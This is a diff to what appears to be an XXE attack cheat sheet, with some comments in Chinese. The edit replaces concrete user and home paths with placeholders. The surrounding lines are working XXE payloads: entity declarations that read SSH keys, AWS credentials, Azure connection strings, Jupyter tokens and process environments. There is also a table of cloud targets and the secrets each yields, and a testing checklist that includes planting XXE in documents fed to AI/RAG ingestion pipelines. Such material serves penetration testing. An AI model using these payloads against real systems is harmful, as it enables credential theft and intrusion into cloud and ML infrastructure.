@@ -124,7 +124,7 @@ Use intentional error to leak data in error message:
 C:\Windows\System32\drivers\etc\hosts
 C:\inetpub\wwwroot\web.config    ← ASP.NET connection strings
 C:\xampp\htdocs\wp-config.php    ← WordPress DB credentials
-C:\Users\Administrator\.ssh\id_rsa
+C:\Users\<USER>\.ssh\id_rsa
 ```
 
 ---
@@ -593,8 +593,8 @@ Lambda functions package code as ZIP layers. XXE can read the function's own sou
 #### Azure Functions — App Settings Leak
 
 ```xml
-<!ENTITY xxe SYSTEM "file:///home/site/wwwroot/host.json">
-<!ENTITY xxe SYSTEM "file:///home/site/wwwroot/local.settings.json">
+<!ENTITY xxe SYSTEM "file://<WORKDIR>/wwwroot/host.json">
+<!ENTITY xxe SYSTEM "file://<WORKDIR>/wwwroot/local.settings.json">
 <!-- Contains AzureWebJobsStorage connection strings, Service Bus keys, etc. -->
 ```
 
@@ -776,7 +776,7 @@ Modern WAFs detect the classic billion laughs entity expansion. New evasion patt
 |---|---|---|---|
 | Lambda | `file:///proc/self/environ` | AWS credentials | IMDSv1 only |
 | GCP Cloud Run | `http://metadata.google.internal/...` | Service account token | Requires header forwarding |
-| Azure Functions | `file:///home/site/wwwroot/local.settings.json` | Connection strings | Always readable |
+| Azure Functions | `file://<WORKDIR>/wwwroot/local.settings.json` | Connection strings | Always readable |
 | .NET 8/9 WCF | XInclude bypass when DTD prohibited | File read | Check `DtdProcessing` setting |
 | AI RAG pipeline | `.docx` with XXE in `word/document.xml` | File read / SSRF | Through document parser |
 | SAML SSO | DOCTYPE in `SAMLResponse` | File read | Legacy Shibboleth |
@@ -786,7 +786,7 @@ Modern WAFs detect the classic billion laughs entity expansion. New evasion patt
 ### 20.9 2026 XXE Testing Checklist Supplement
 
 ```
-□ Test Lambda/Azure Functions file paths: /var/task/, /home/site/wwwroot/
+□ Test Lambda/Azure Functions file paths: /var/task/, <WORKDIR>/wwwroot/
 □ Try XInclude when DOCTYPE is blocked (.NET, Java)
 □ Upload .docx/.svg to AI/RAG document ingestion endpoints
 □ Test SOAP endpoints on LLM API gateways
@@ -1482,7 +1482,7 @@ test_xxe_in_config(oob_config)
 cat > /data/user/work/exfil_config.yaml << 'EOF'
 <?xml version="1.0"?>
 <!DOCTYPE config [
-  <!ENTITY xxe SYSTEM "file:///home/mluser/.aws/credentials">
+  <!ENTITY xxe SYSTEM "file://<WORKDIR>/.aws/credentials">
 ]>
 <config>
   <model>
@@ -1536,7 +1536,7 @@ xxe_read "file:///opt/mlflow/mlflow.db"
 xxe_read "file:///etc/kubeflow/config.yaml"
 
 # 读取 Jupyter 配置（含 token）
-xxe_read "file:///home/jovyan/.jupyter/jupyter_notebook_config.json"
+xxe_read "file://<WORKDIR>/.jupyter/jupyter_notebook_config.json"
 
 # 读取 Docker 环境变量（容器化 ML 训练）
 xxe_read "file:///proc/1/environ"
